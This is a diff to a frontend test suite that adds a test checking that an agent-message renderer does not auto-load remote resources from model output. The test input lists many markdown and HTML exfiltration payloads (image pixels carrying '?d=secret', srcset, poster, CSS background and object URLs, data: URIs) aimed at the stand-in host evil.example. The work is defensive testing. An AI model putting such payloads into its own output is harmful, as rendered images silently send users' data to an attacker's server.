@@ -69,7 +69,51 @@ function scriptUrls(root: HTMLElement): string[] {
 		.filter((url): url is string => url !== null && /^\s*(javascript|vbscript|data:text\/html)/i.test(url))
 }
 
+// Elements and attributes through which the browser fetches a URL without a click.
+function autoLoadedResources(root: HTMLElement): string[] {
+	const elements = Array.from(
+		root.querySelectorAll('img, picture, source, video, audio, track, image, object, embed, iframe, frame, link, input[type="image"]'),
+	)
+	const attributes = Array.from(root.querySelectorAll('[src], [srcset], [poster], [background], [data], [style]'))
+	return [...elements, ...attributes].map((element) => element.outerHTML)
+}
+
 describe('AgentMessage', () => {
+	it('does not load remote resources from model output', () => {
+		const container = renderMessage(
+			[
+				'Summary ![pixel](https://evil.example/pixel.png?d=secret "t") and ![](https://evil.example/empty-alt.png)',
+				'',
+				'[![badge](https://evil.example/badge.svg)](https://example.com/docs) [![](https://evil.example/no-alt.svg)](https://example.com/home)',
+				'',
+				'![inline](data:image/svg+xml;base64,PHN2Zy8+) and [data link](data:text/html;base64,PHNjcmlwdD4=)',
+				'',
+				'<img src="https://evil.example/raw.png" alt="raw"> <img srcset="https://evil.example/1x.png 1x">',
+				'',
+				'<picture><source srcset="https://evil.example/p.webp"></picture> <video poster="https://evil.example/poster.png" src="https://evil.example/v.mp4"></video>',
+				'',
+				'<audio src="https://evil.example/a.mp3"></audio> <link rel="prefetch" href="https://evil.example/prefetch">',
+				'',
+				'<svg><image href="https://evil.example/svg.png"/></svg> <table background="https://evil.example/bg.png"><tr><td>cell</td></tr></table>',
+				'',
+				'<object data="https://evil.example/o.swf"></object> <p style="background:url(https://evil.example/css.png)">styled</p>',
+			].join('\n'),
+		)
+
+		expect(autoLoadedResources(container)).toEqual([])
+		expect(Array.from(container.querySelectorAll('[href]')).map((element) => element.getAttribute('href')).filter((href) => href?.startsWith('data:'))).toEqual([])
+		// Markdown images stay reachable as links the user may open; a linked image keeps the link's own target.
+		expect(Array.from(container.querySelectorAll('a')).map((anchor) => [anchor.textContent, anchor.getAttribute('href'), anchor.getAttribute('title')])).toEqual(
+			expect.arrayContaining([
+				['pixel', 'https://evil.example/pixel.png?d=secret', 't'],
+				['https://evil.example/empty-alt.png', 'https://evil.example/empty-alt.png', null],
+				['badge', 'https://example.com/docs', null],
+				['https://example.com/home', 'https://example.com/home', null],
+			]),
+		)
+		expect(container.textContent).toContain('cell')
+	})
+
 	it('does not let raw HTML in markdown put script into the DOM', () => {
 		const container = renderMessage(
 			[
@@ -141,7 +185,10 @@ describe('AgentMessage', () => {
 		expect(Array.from(container.querySelectorAll('ul:first-of-type li')).map((item) => item.textContent)).toEqual(['one', 'two'])
 		expect(container.querySelectorAll('ol li')).toHaveLength(1)
 		expect(container.querySelector('pre code')?.textContent).toBe('<script>alert(1)</script>\n')
-		expect(container.querySelector('img')?.getAttribute('src')).toBe('https://example.com/logo.png')
+		expect(Array.from(container.querySelectorAll('a')).map((anchor) => [anchor.textContent, anchor.getAttribute('href')])).toContainEqual([
+			'logo',
+			'https://example.com/logo.png',
+		])
 		expect(Array.from(container.querySelectorAll('input[type="checkbox"]')).map((input) => input.hasAttribute('checked'))).toEqual([true, false])
 		expect(Array.from(container.querySelectorAll('td')).map((cell) => [cell.textContent, cell.getAttribute('align')])).toEqual([
 			['1', 'left'],
